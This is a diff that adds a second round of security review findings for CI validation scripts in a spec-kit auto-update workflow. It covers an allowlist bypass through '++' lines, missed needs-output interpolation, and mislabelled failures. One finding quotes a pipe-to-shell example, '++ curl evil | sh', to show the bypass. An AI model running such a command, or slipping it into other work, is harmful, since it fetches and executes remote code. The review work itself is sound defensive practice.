@@ -147,3 +147,45 @@ MVP = Phases 1–3 (validator, allowlist, failure-arm routing). Then US1 (e2e ga
   - .github/scripts/validate_candidate_result.py
 
   Detail: Open with O_NOFOLLOW, fstat the descriptor and hash in chunks. The window is small because the artifact is already downloaded.
+
+## Review Gate Round 2 Findings
+
+- [ ] Review finding: preflight_lines_ok skips content lines starting with +++/---, bypassing the allowlist
+
+  Added lines whose text begins with '++' (or removed lines beginning '--') are treated as diff headers and are neither validated against ASSIGN nor counted in the added/removed balance.
+
+  - .github/scripts/check_version_bump_paths.py
+
+  Detail: A line like '++ curl evil | sh' next to a legit SPECKIT_SUPPORTED_VERSION bump passes. Skip headers only before the first @@ hunk and add a '+++ payload' fixture.
+
+- [ ] Review finding: Credentialed-job gate misses needs['x'].outputs / toJSON(needs) interpolation and env-routed values
+
+  The check only reads run/with and matches the literal 'needs.<job>.outputs.' spelling, so bracket-form needs, toJSON(needs), and env: values reaching a run: are not detected.
+
+  - .github/scripts/verify-candidate-credential-isolation.py
+
+  Detail: Match needs\s*(\.|\[) and toJSON(needs, and scan env: values that land in a run: via ${{ }} in the same step.
+
+- [ ] Review finding: Version mismatch in validate_candidate_result is reported as 'malformed'
+
+  A WANT_VERSION mismatch has no dedicated refusal reason, so a well-formed envelope for a different version is reported as 'malformed'.
+
+  - .github/scripts/validate_candidate_result.py
+
+  Detail: Add a 'wrong-version' reason and fixture, or fold it into claim-disagrees explicitly in data-model.md.
+
+- [ ] Review finding: Validator self-test has no want_version case
+
+  The WANT_VERSION branch and its env wiring in main() have no failing fixture, although all three credentialed consumers set it.
+
+  - .github/scripts/verify-candidate-result-validator.py
+
+  Detail: Add a want_version case key and a wrong-version-refused case.
+
+- [ ] Review finding: Failed verify envelope write turns a genuine pass into a mislabelled failure
+
+  If the jq envelope write fails, only a warning is logged. act then refuses the pass as 'missing' and takes the failure arm with a misleading message.
+
+  - .github/workflows/auto-update-spec-kit.yml
+
+  Detail: Fail-closed but mislabelled. Reword the warning to say a missing envelope turns a pass into a failure, or retry the write.
